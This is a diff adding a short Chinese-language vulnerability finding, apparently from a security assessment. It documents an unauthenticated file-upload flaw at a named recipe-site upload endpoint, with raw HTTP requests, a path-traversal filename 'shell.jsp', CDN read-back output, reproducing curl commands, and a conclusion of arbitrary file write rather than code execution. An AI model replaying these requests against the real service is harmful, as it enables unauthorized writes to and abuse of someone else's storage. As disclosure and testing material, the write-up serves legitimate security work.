@@ -1,0 +1,37 @@
+### 1. 上传（无鉴权）
+POST /Uploader/doUploadDish.jsp?imageType=dishes&sid=1 HTTP/1.1
+Host: upload.icaipu.cn
+Content-Type: multipart/form-data; boundary=----x
+
+------x
+Content-Disposition: form-data; name="file"; filename="../../shell.jsp"
+Content-Type: application/octet-stream
+
+<%@ page import="java.util.*" %>
+------x--
+
+### 响应
+HTTP/1.1 200
+{"filename":"https://img.icaipu.cn/imglib/01/00/00/00/dishes/<uuid>.png","imgname":"blob","imageType":"png"}
+
+### 2. 回读验证（公网 CDN，OSS 静态桶）
+GET https://img.icaipu.cn/imglib/01/00/00/00/dishes/<uuid>.png HTTP/2
+Host: img.icaipu.cn
+
+HTTP/2 200
+content-type: image/png
+x-oss-object-type: Normal
+
+<%@ page import="java.util.*" %>   <- 原始内容原样返回，扩展名被强制 .png
+
+### 3. curl 等效命令
+curl -sS -X POST "http://<UPLOAD_IP>/Uploader/doUploadDish.jsp?imageType=dishes&sid=1" \
+  -H "Host: <UPLOAD_HOST>" \
+  -F 'file=@probe.txt;filename=../../shell.jsp;type=application/octet-stream'
+
+curl -sS -D- "<返回的 filename URL>" -o got.bin && cmp probe.txt got.bin && echo SAME
+
+### 4. 结论
+- 任意文件名（含路径穿越串）与任意内容均被接收；
+- 后端强制扩展名 png + uuid 随机对象名；
+- 落在阿里云 OSS imglib 桶 → 静态存储，不解析执行 → 任意文件写入 / 存储污染，非 RCE。
